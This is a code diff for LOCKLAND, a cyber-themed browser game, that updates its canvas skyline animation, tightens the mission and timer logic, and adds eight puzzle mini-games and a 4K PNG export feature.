+      for (let wy = y + 10; wy < h - 14; wy += 11) {
+        for (let wx = 0; wx < b.cols; wx++) {
+          if (((idx + wy + wx) % 3) !== 0) {
+            ctx.globalAlpha = 0.22 + 0.35 * Math.abs(Math.sin(tick + idx + wy));
+            ctx.fillRect(b.x + 4 + wx * 6, wy, 3.5, 5);
+          }
+        }
+      }
       ctx.globalAlpha = 1;
+
+      // Neon crown bar
+      ctx.fillStyle = neon;
+      ctx.fillRect(b.x + 1, y, b.bw - 2, 3);
     });
 
-    // Data rain
-    ctx.fillStyle = '#00f0ff';
-    particles.forEach(p => {
-      p.y += p.vy;
-      if (p.y > h) { p.y = 0; p.x = Math.random() * w; }
-      ctx.globalAlpha = 0.3;
-      ctx.fillRect(p.x, p.y, p.size, p.size * 3);
+    // Flying Cyber-Drones / Traffic
+    drones.forEach(dr => {
+      dr.x += dr.vx;
+      if (dr.x > w + 20) dr.x = -20;
+      if (dr.x < -20) dr.x = w + 20;
+      ctx.fillStyle = dr.vx > 0 ? '#00f0ff' : '#ffd166';
+      ctx.fillRect(dr.x, dr.y, 7, 2);
     });
-    ctx.globalAlpha = 1;
+
+    // Data Rain
+    ctx.strokeStyle = 'rgba(0, 240, 255, 0.25)'; ctx.lineWidth = 1;
+    rain.forEach(r => {
+      r.y += r.vy; if (r.y > h) { r.y = 0; r.x = Math.random() * w; }
+      ctx.beginPath(); ctx.moveTo(r.x, r.y); ctx.lineTo(r.x, r.y + r.len); ctx.stroke();
+    });
 
     // 6 Clickable Skyline Hotspots
     hotspots.forEach((hs, idx) => {
@@ -1095,29 +1136,20 @@ function initCityCanvas() {
       const col = isCleared ? '#00f0ff' : '#ff2a5f';
       const pulseR = hs.r + Math.sin(tick * 3 + idx) * 5;
 
-      // Vertical beam down to skyline
-      ctx.strokeStyle = col;
-      ctx.globalAlpha = isHover ? 0.7 : 0.25;
+      ctx.strokeStyle = col; ctx.globalAlpha = isHover ? 0.75 : 0.3;
       ctx.beginPath(); ctx.moveTo(hs.x, hs.y + hs.r); ctx.lineTo(hs.x, h); ctx.stroke();
 
-      // Pulsing outer ring
-      ctx.globalAlpha = isHover ? 0.9 : 0.45;
-      ctx.lineWidth = isHover ? 2.5 : 1.5;
+      ctx.globalAlpha = isHover ? 0.95 : 0.5; ctx.lineWidth = isHover ? 2.6 : 1.6;
       ctx.beginPath(); ctx.arc(hs.x, hs.y, pulseR, 0, Math.PI * 2); ctx.stroke();
 
-      // Core beacon hex/circle
       ctx.globalAlpha = 1;
-      ctx.fillStyle = isHover ? '#ffd166' : '#050b18';
-      ctx.beginPath(); ctx.arc(hs.x, hs.y, 16, 0, Math.PI * 2); ctx.fill();
-      ctx.strokeStyle = isHover ? '#fff' : col;
-      ctx.lineWidth = 2.2;
-      ctx.stroke();
+      ctx.fillStyle = isHover ? '#ffd166' : '#040a18';
+      ctx.beginPath(); ctx.arc(hs.x, hs.y, 17, 0, Math.PI * 2); ctx.fill();
+      ctx.strokeStyle = isHover ? '#fff' : col; ctx.lineWidth = 2.4; ctx.stroke();
 
-      // District code text
-      ctx.fillStyle = isHover ? '#04070e' : '#ffffff';
+      ctx.fillStyle = isHover ? '#03060d' : '#ffffff';
       ctx.font = 'bold 10px Orbitron, sans-serif';
-      ctx.textAlign = 'center';
-      ctx.textBaseline = 'middle';
+      ctx.textAlign = 'center'; ctx.textBaseline = 'middle';
       ctx.fillText(DISTRICTS[idx].code, hs.x, hs.y);
     });
 
@@ -1137,7 +1169,7 @@ function renderDistricts() {
     card.onclick = () => enterDistrict(d.id);
     card.innerHTML = `
       <div class="d-top">
-        <span class="d-tag">${cleared ? 'SECURED' : 'UNDER SIEGE'}</span>
+        <span class="d-tag">${cleared ? 'SECURED (30/30)' : 'UNDER SIEGE • 30 CASES'}</span>
         <span class="d-num">${d.code} // ${d.zone.toUpperCase()}</span>
       </div>
       <div class="d-name">${d.name}</div>
@@ -1151,7 +1183,7 @@ function renderDistricts() {
   });
 }
 
-/* ================= QUANTUM PORTAL + MISSION ENGINE ================= */
+/* ================= MISSION ENGINE ================= */
 function showCityView() {
   clearInterval(timerInterval);
   document.getElementById('mission-view').style.display = 'none';
@@ -1174,7 +1206,7 @@ function enterDistrict(id) {
     document.getElementById('mission-view').style.display = 'block';
     document.getElementById('mission-district-label').textContent = `${d.code} ${d.name} // VS ${d.division}`;
     loadCase();
-  }, 520);
+  }, 500);
 }
 
 function loadCase() {
@@ -1213,13 +1245,9 @@ function updateRigUI() {
 }
 
 function runTool(tool, btn) {
-  if (!state.pro && rigEnergy < tool.cost) {
-    flashSFX('LOW RIG ENERGY!'); return;
-  }
+  if (!state.pro && rigEnergy < tool.cost) { flashSFX('LOW RIG ENERGY!'); return; }
   if (!state.pro) rigEnergy = Math.max(0, rigEnergy - tool.cost);
-  updateRigUI();
-  btn.disabled = true;
-  playTone(640, 0.08, 'square');
+  updateRigUI(); btn.disabled = true; playTone(640, 0.08, 'square');
 
   const c = activeDistrict.cases[activeCaseIdx];
   const box = document.getElementById('clues-box');
@@ -1234,8 +1262,7 @@ function runTool(tool, btn) {
   box.appendChild(div);
 
   if (!ambushTriggered && activeCaseIdx === 0 && box.children.length === 1) {
-    ambushTriggered = true;
-    setTimeout(triggerAmbush, 420);
+    ambushTriggered = true; setTimeout(triggerAmbush, 420);
   }
 }
 
@@ -1248,40 +1275,30 @@ function useHint() {
   hintStage++;
   box.textContent = `VANCE LEAD (${hintStage}/3): ${msg}`;
   box.classList.add('show');
-  updateRigUI();
-  playTone(820, 0.1, 'sine');
+  updateRigUI(); playTone(820, 0.1, 'sine');
 }
 
 function triggerAmbush() {
-  clearInterval(timerInterval);
-  playTone(170, 0.28, 'sawtooth');
-  document.getElementById('ambush-text').textContent =
-    `${activeDistrict.division} is jamming your ${activeDistrict.name} relay! Smash COUNTER-PULSE [E] now!`;
+  clearInterval(timerInterval); playTone(170, 0.28, 'sawtooth');
+  document.getElementById('ambush-text').textContent = `${activeDistrict.division} is jamming your ${activeDistrict.name} relay! Smash [E] COUNTER-PULSE now!`;
   document.getElementById('ambush-overlay').style.display = 'grid';
 }
-
 function defeatAmbush() {
   document.getElementById('ambush-overlay').style.display = 'none';
-  flashSFX('JAMMER SHATTERED!');
-  playTone(880, 0.14, 'triangle');
-  state.vault += 2500;
-  rigEnergy = Math.min(100, rigEnergy + 15);
+  flashSFX('JAMMER SHATTERED!'); playTone(880, 0.14, 'triangle');
+  state.vault += 2500; rigEnergy = Math.min(100, rigEnergy + 15);
   saveState(); updateRigUI(); startTimer();
 }
 
 function startTimer() {
-  clearInterval(timerInterval);
-  timeLeft = 22.0;
-  const bar = document.getElementById('timer-bar');
-  bar.style.width = '100%';
+  clearInterval(timerInterval); timeLeft = 22.0;
+  const bar = document.getElementById('timer-bar'); bar.style.width = '100%';
   timerInterval = setInterval(() => {
     timeLeft -= 0.2;
     bar.style.width = Math.max(0, (timeLeft / 22.0) * 100) + '%';
     if (timeLeft <= 0) {
-      clearInterval(timerInterval);
-      flashSFX('TIME EXPIRED!');
-      state.streak = 0; saveState();
-      setTimeout(nextCaseOrFinish, 800);
+      clearInterval(timerInterval); flashSFX('TIME EXPIRED!');
+      state.streak = 0; saveState(); setTimeout(nextCaseOrFinish, 800);
     }
   }, 200);
 }
@@ -1292,28 +1309,29 @@ function submitVerdict(choseLockdown) {
   const correct = (choseLockdown === c.isThreat);
   if (correct) {
     state.streak = Math.min(7, state.streak + 1);
-    state.vault += c.risk;
-    state.casesSolved += 1;
+    state.vault += c.risk; state.casesSolved += 1;
     playTone(740, 0.12, 'triangle'); setTimeout(() => playTone(980, 0.16, 'sine'), 100);
     flashSFX(choseLockdown ? `LOCKED! +$${c.risk.toLocaleString()}` : `CLEAR! +$${c.risk.toLocaleString()}`);
   } else {
-    state.streak = 0;
-    playTone(155, 0.3, 'sawtooth');
-    flashSFX('BREACH MISSED!');
+    state.streak = 0; playTone(155, 0.3, 'sawtooth'); flashSFX('BREACH MISSED!');
   }
   saveState();
-  setTimeout(nextCaseOrFinish, 850);
+  setTimeout(nextCaseOrFinish, 820);
 }
 
 function nextCaseOrFinish() {
   activeCaseIdx++;
+  // Launch one of Dr. Maya's 8 Cognitive Mini-Games every 2 cases!
   if (activeCaseIdx < activeDistrict.cases.length) {
-    loadCase();
+    if (activeCaseIdx % 2 === 0) {
+      pendingAfterMaya = () => loadCase();
+      launchMayaGame((activeDistrict.id + activeCaseIdx) % 8);
+    } else {
+      loadCase();
+    }
   } else {
     if (!state.cleared.includes(activeDistrict.id)) {
-      state.cleared.push(activeDistrict.id);
-      state.vault += 15000;
-      saveState();
+      state.cleared.push(activeDistrict.id); state.vault += 25000; saveState();
     }
     flashSFX(`${activeDistrict.name} LIT!`);
     setTimeout(showCityView, 900);
@@ -1324,6 +1342,166 @@ function flashSFX(text) {
   const el = document.getElementById('sfx-stamp');
   el.textContent = text; el.classList.add('show');
   setTimeout(() => el.classList.remove('show'), 850);
+}
+
+/* ================= DR. MAYA'S 8 COGNITIVE MINI-GAMES ================= */
+const MAYA_GAMES = [
+  { name: '1. CHESS TACTIC (KNIGHT FORK)', desc: 'Select the square where your Knight forks both the Black King (e8) and Rook (a8)!' },
+  { name: '2. GO CAPTURE (ATARI)', desc: 'NULL stones are surrounded with 1 liberty left. Click the glowing intersection to capture!' },
+  { name: '3. DOMINO CHAIN LOCK', desc: 'Match the open end [ 6 ] of the forensic chain to seal the vault!' },
+  { name: '4. WAVE PHASE LOCK', desc: 'Tune the frequency slider to exactly 74 Hz to lock onto the clean signal!' },
+  { name: '5. HEX CIPHER DECODE', desc: 'Decode ASCII Hex 0x58 0x49 into the 2-letter ancient root:' },
+  { name: '6. PATTERN MATRIX', desc: 'Complete the cryptographic sequence: 3, 9, 27, 81, ___' },
+  { name: '7. BINARY PACKET FILTER', desc: 'Click the ONLY malicious packet carrying the 0xFF overflow flag!' },
+  { name: '8. REFLEX SIGNAL LOCK', desc: 'Hit LOCK SIGNAL when the scanner bar enters the glowing cyan zone!' }
+];
+
+function openBrainLabMenu() {
+  pendingAfterMaya = null;
+  document.getElementById('maya-game-title').textContent = '8 COGNITIVE MINI-GAMES';
+  document.getElementById('maya-game-desc').textContent = 'Select any of Dr. Maya’s cognitive drills to earn +$5,000 Vault Bonus & +25% Rig Energy:';
+  const body = document.getElementById('maya-game-body');
+  body.innerHTML = `<div class="maya-opts">${MAYA_GAMES.map((g, i) => `<button class="maya-btn" onclick="launchMayaGame(${i})">${g.name}</button>`).join('')}</div>`;
+  document.getElementById('maya-modal').style.display = 'grid';
+}
+
+function winMaya(msg) {
+  state.vault += 5000; rigEnergy = Math.min(100, rigEnergy + 25); saveState(); updateRigUI();
+  playTone(880, 0.14, 'triangle'); flashSFX(msg || '+$5,000 BRAIN BONUS!');
+  closeMayaGame();
+}
+
+function closeMayaGame() {
+  document.getElementById('maya-modal').style.display = 'none';
+  if (pendingAfterMaya) { const fn = pendingAfterMaya; pendingAfterMaya = null; fn(); }
+}
+
+function launchMayaGame(idx) {
+  const g = MAYA_GAMES[idx % 8];
+  document.getElementById('maya-game-title').textContent = g.name;
+  document.getElementById('maya-game-desc').textContent = g.desc;
+  const body = document.getElementById('maya-game-body');
+  document.getElementById('maya-modal').style.display = 'grid';
+
+  if (idx === 0) { // Chess Fork
+    body.innerHTML = `<div class="maya-opts">
+      <button class="maya-btn" onclick="winMaya('KNIGHT FORK! +$5,000')">c7 (FORK KING &amp; ROOK)</button>
+      <button class="maya-btn" onclick="flashSFX('TRY AGAIN!')">b5</button>
+      <button class="maya-btn" onclick="flashSFX('TRY AGAIN!')">f6</button>
+    </div>`;
+  } else if (idx === 1) { // Go Atari
+    body.innerHTML = `<div class="maya-grid-4">
+      <div class="maya-cell">⚫</div><div class="maya-cell" style="border-color:var(--gold);color:var(--gold);" onclick="winMaya('ATARI CAPTURE! +$5,000')">⊕</div><div class="maya-cell">⚫</div><div class="maya-cell">·</div>
+      <div class="maya-cell">⚫</div><div class="maya-cell" style="color:var(--crimson);">⚪</div><div class="maya-cell">⚫</div><div class="maya-cell">·</div>
+    </div>`;
+  } else if (idx === 2) { // Domino Chain
+    body.innerHTML = `<div style="font-family:var(--f-mono);margin-bottom:10px;color:var(--cyan);">OPEN CHAIN: [ 2 | 4 ] — [ 4 | 6 ] — [ ? ]</div>
+    <div class="maya-opts">
+      <button class="maya-btn" onclick="flashSFX('MISMATCH!')">[ 3 | 5 ]</button>
+      <button class="maya-btn" onclick="winMaya('CHAIN LOCKED! +$5,000')">[ 6 | 1 ]</button>
+      <button class="maya-btn" onclick="flashSFX('MISMATCH!')">[ 2 | 2 ]</button>
+    </div>`;
+  } else if (idx === 3) { // Wave Phase Lock
+    body.innerHTML = `<div style="font-family:var(--f-mono);margin:10px 0;">CURRENT FREQ: <strong id="wave-val" style="color:var(--cyan);">50 Hz</strong> (TARGET: 74 Hz)</div>
+    <input type="range" min="40" max="100" value="50" style="width:100%;" oninput="document.getElementById('wave-val').textContent=this.value+' Hz'; if(this.value==74) winMaya('PHASE LOCKED! +$5,000');" />`;
+  } else if (idx === 4) { // Hex Cipher
+    body.innerHTML = `<div class="maya-opts">
+      <button class="maya-btn" onclick="winMaya('DECODED XI! +$5,000')">XI</button>
+      <button class="maya-btn" onclick="flashSFX('WRONG HEX!')">AZ</button>
+      <button class="maya-btn" onclick="flashSFX('WRONG HEX!')">OK</button>
+    </div>`;
+  } else if (idx === 5) { // Pattern Matrix
+    body.innerHTML = `<div class="maya-opts">
+      <button class="maya-btn" onclick="flashSFX('TRY AGAIN!')">162</button>
+      <button class="maya-btn" onclick="winMaya('SEQUENCE LOCKED! +$5,000')">243</button>
+      <button class="maya-btn" onclick="flashSFX('TRY AGAIN!')">324</button>
+    </div>`;
+  } else if (idx === 6) { // Binary Packet Filter
+    body.innerHTML = `<div class="maya-opts">
+      <button class="maya-btn" onclick="flashSFX('CLEAN PACKET!')">0x01 SAFE</button>
+      <button class="maya-btn" onclick="flashSFX('CLEAN PACKET!')">0x14 SAFE</button>
+      <button class="maya-btn" style="border-color:var(--crimson);" onclick="winMaya('OVERFLOW BLOCKED! +$5,000')">0xFF OVERFLOW</button>
+    </div>`;
+  } else { // Reflex Lock
+    body.innerHTML = `<div style="position:relative;height:28px;background:#03060d;border:1px solid var(--cyan);border-radius:6px;overflow:hidden;margin:12px 0;">
+      <div style="position:absolute;left:42%;width:16%;top:0;bottom:0;background:rgba(0,240,255,0.35);"></div>
+      <div id="reflex-bar" style="position:absolute;left:0%;width:6%;top:0;bottom:0;background:var(--gold);"></div>
+    </div>
+    <button class="maya-btn" style="width:100%;" onclick="checkReflex()">LOCK SIGNAL NOW</button>`;
+    let pos = 0, dir = 1;
+    window._reflexIv = setInterval(() => {
+      const el = document.getElementById('reflex-bar');
+      if (!el) { clearInterval(window._reflexIv); return; }
+      pos += dir * 3.2; if (pos >= 94 || pos <= 0) dir *= -1;
+      el.style.left = pos + '%'; window._reflexPos = pos;
+    }, 30);
+  }
+}
+function checkReflex() {
+  clearInterval(window._reflexIv);
+  if (window._reflexPos >= 38 && window._reflexPos <= 58) winMaya('REFLEX LOCK! +$5,000');
+  else { flashSFX('MISSED ZONE!'); closeMayaGame(); }
+}
+
+/* ================= 4K UHD ASSET VAULT GENERATOR ================= */
+function openAssetVault() { document.getElementById('vault-modal').style.display = 'grid'; }
+
+function export4KAsset(type) {
+  const c = document.createElement('canvas');
+  if (type === 'reel') { c.width = 2160; c.height = 3840; }
+  else if (type === 'icon') { c.width = 2048; c.height = 2048; }
+  else { c.width = 3840; c.height = 2160; }
+
+  const ctx = c.getContext('2d');
+  const W = c.width, H = c.height;
+
+  // Deep obsidian-cyan radial backdrop
+  const grd = ctx.createRadialGradient(W * 0.5, H * 0.28, 80, W * 0.5, H * 0.5, Math.max(W, H) * 0.8);
+  grd.addColorStop(0, '#0f2752'); grd.addColorStop(0.55, '#050b18'); grd.addColorStop(1, '#02040a');
+  ctx.fillStyle = grd; ctx.fillRect(0, 0, W, H);
+
+  // 4K Skyline Silhouette
+  const cols = 42, bw = W / cols;
+  for (let i = 0; i < cols; i++) {
+    const bh = H * (0.18 + ((i * 37) % 24) / 100);
+    const y = H - bh;
+    const isCyan = (i % 3 !== 0);
+    ctx.fillStyle = '#040914'; ctx.fillRect(i * bw, y, bw - 8, bh);
+    ctx.strokeStyle = isCyan ? 'rgba(0,240,255,0.45)' : 'rgba(255,42,95,0.45)';
+    ctx.lineWidth = 4; ctx.strokeRect(i * bw, y, bw - 8, bh);
+    ctx.fillStyle = isCyan ? '#00f0ff' : '#ff2a5f';
+    ctx.fillRect(i * bw, y, bw - 8, 10);
+  }
+
+  // Outer frame
+  ctx.strokeStyle = '#00f0ff'; ctx.lineWidth = 18; ctx.strokeRect(60, 60, W - 120, H - 120);
+
+  // Wordmark
+  ctx.textAlign = 'center';
+  ctx.fillStyle = '#ffffff';
+  ctx.font = `900 ${type === 'icon' ? 260 : 320}px Orbitron, sans-serif`;
+  ctx.fillText('LOCKLAND', W / 2, H * (type === 'scorecard' ? 0.26 : 0.44));
+
+  ctx.fillStyle = '#00f0ff';
+  ctx.font = `bold ${type === 'icon' ? 68 : 78}px JetBrains Mono, monospace`;
+  ctx.fillText('SOSH FORCE // 180-CASE CYBER FORENSICS', W / 2, H * (type === 'scorecard' ? 0.34 : 0.53));
+
+  if (type === 'scorecard') {
+    const rank = state.cleared.length >= 6 ? 'LOCKLAND LEGEND' : state.cleared.length >= 3 ? 'SOSH COMMANDER' : 'FIELD AGENT';
+    ctx.fillStyle = '#00ff9d'; ctx.font = 'bold 120px JetBrains Mono, monospace';
+    ctx.fillText(`VAULT PROTECTED: $${state.vault.toLocaleString()}`, W / 2, H * 0.50);
+    ctx.fillStyle = '#ffd166'; ctx.font = 'bold 92px JetBrains Mono, monospace';
+    ctx.fillText(`DISTRICTS LIT: ${state.cleared.length}/6   |   CASES: ${state.casesSolved}/180   |   ${rank}`, W / 2, H * 0.62);
+  } else {
+    ctx.fillStyle = '#ffd166'; ctx.font = `bold ${type === 'icon' ? 56 : 64}px JetBrains Mono, monospace`;
+    ctx.fillText('SIGNAL OVER STATIC HOLDINGS • SIGNALOVERSTATICMEDIA.COM', W / 2, H * 0.62);
+  }
+
+  const a = document.createElement('a');
+  a.download = `LOCKLAND_4K_${type.toUpperCase()}.png`;
+  a.href = c.toDataURL('image/png');
+  a.click();
+  flashSFX('4K PNG EXPORTED!');
 }
 
 /* ================= MODALS, LEADERBOARD & STRIPE/KV SYNC ================= */
@@ -1341,8 +1519,7 @@ async function redeemCode() {
   msg.style.color = 'var(--cyan)'; msg.textContent = 'Verifying with SOSH Cloudflare API...';
   try {
     const res = await fetch(`${API_ENDPOINT}/api/redeem`, {
-      method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ code: val })
+      method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ code: val })
     });
     const data = await res.json();
     if (data.ok) {
@@ -1350,12 +1527,8 @@ async function redeemCode() {
       if (data.hints) state.hints += data.hints;
       saveState(); updateRigUI();
       msg.style.color = 'var(--green)'; msg.textContent = data.message || 'Activated!';
-    } else {
-      msg.style.color = 'var(--crimson)'; msg.textContent = data.error || 'Invalid or already redeemed code.';
-    }
-  } catch (e) {
-    msg.style.color = 'var(--crimson)'; msg.textContent = 'Could not reach SOSH API. Check connection.';
-  }
+    } else { msg.style.color = 'var(--crimson)'; msg.textContent = data.error || 'Invalid code.'; }
+  } catch (e) { msg.style.color = 'var(--crimson)'; msg.textContent = 'Could not reach SOSH API.'; }
 }
 
 function openLeaderboardModal() {
@@ -1379,48 +1552,28 @@ async function submitLeaderboardScore() {
   const tag = document.getElementById('lb-tag-input').value.trim().toUpperCase().replace(/[^A-Z0-9_]/g, '');
   if (!tag) return;
   state.tag = tag; saveState();
-  const st = document.getElementById('lb-status');
-  st.textContent = 'Syncing score...';
+  const st = document.getElementById('lb-status'); st.textContent = 'Syncing score...';
   try {
     await fetch(`${API_ENDPOINT}/api/leaderboard`, {
       method: 'POST', headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ tag, vault: state.vault, grade: state.cleared.length >= 6 ? 'S+' : 'A', time: 45 })
     });
-    st.textContent = `Score locked for ${tag}!`;
-    loadLeaderboard();
+    st.textContent = `Score locked for ${tag}!`; loadLeaderboard();
   } catch (e) { st.textContent = 'Saved locally (offline mode).'; loadLeaderboard(); }
 }
 
 function openScorecard() {
   document.getElementById('sc-vault').textContent = '$' + state.vault.toLocaleString();
   document.getElementById('sc-districts').textContent = `${state.cleared.length}/6`;
-  document.getElementById('sc-cases').textContent = state.casesSolved;
+  document.getElementById('sc-cases').textContent = `${state.casesSolved}/180`;
   const rank = state.cleared.length >= 6 ? 'LOCKLAND LEGEND' : state.cleared.length >= 3 ? 'SOSH COMMANDER' : 'FIELD AGENT';
   document.getElementById('sc-rank').textContent = rank;
   document.getElementById('scorecard-modal').style.display = 'grid';
 }
-function downloadScorecardPNG() {
-  const c = document.createElement('canvas'); c.width = 960; c.height = 540;
-  const ctx = c.getContext('2d');
-  const grd = ctx.createLinearGradient(0, 0, 960, 540);
-  grd.addColorStop(0, '#071326'); grd.addColorStop(1, '#04070e');
-  ctx.fillStyle = grd; ctx.fillRect(0, 0, 960, 540);
-  ctx.strokeStyle = '#00f0ff'; ctx.lineWidth = 6; ctx.strokeRect(20, 20, 920, 500);
-  ctx.fillStyle = '#00f0ff'; ctx.font = 'bold 44px sans-serif'; ctx.fillText('LOCKLAND // SOSH COMMAND', 54, 100);
-  ctx.fillStyle = '#8298ba'; ctx.font = '19px monospace'; ctx.fillText('SIGNAL OVER STATIC HOLDINGS — OFFICIAL DEFENDER SCORECARD', 54, 138);
-  ctx.fillStyle = '#00ff9d'; ctx.font = 'bold 38px monospace'; ctx.fillText(`VAULT PROTECTED: $${state.vault.toLocaleString()}`, 54, 240);
-  ctx.fillStyle = '#ffffff'; ctx.font = 'bold 30px monospace';
-  ctx.fillText(`DISTRICTS LIT: ${state.cleared.length}/6   |   CASES SOLVED: ${state.casesSolved}`, 54, 310);
-  ctx.fillStyle = '#ffd166'; ctx.fillText(`RANK: ${document.getElementById('sc-rank').textContent}`, 54, 385);
-  ctx.fillStyle = '#8298ba'; ctx.font = '16px monospace'; ctx.fillText('PLAY LOCKLAND AT SIGNALOVERSTATICMEDIA.COM', 54, 475);
-  const a = document.createElement('a'); a.download = 'LOCKLAND_SOSH_Scorecard.png'; a.href = c.toDataURL('image/png'); a.click();
-}
 
 /* ================= KEYBOARD SHORTCUTS ================= */
 window.addEventListener('keydown', (e) => {
-  if (document.getElementById('ambush-overlay').style.display === 'grid' && e.key.toLowerCase() === 'e') {
-    defeatAmbush(); return;
-  }
+  if (document.getElementById('ambush-overlay').style.display === 'grid' && e.key.toLowerCase() === 'e') { defeatAmbush(); return; }
   if (document.getElementById('mission-view').style.display === 'block' && e.key >= '1' && e.key <= '7') {
     const btns = document.querySelectorAll('#tools-bar .tool-btn');
     const b = btns[Number(e.key) - 1];
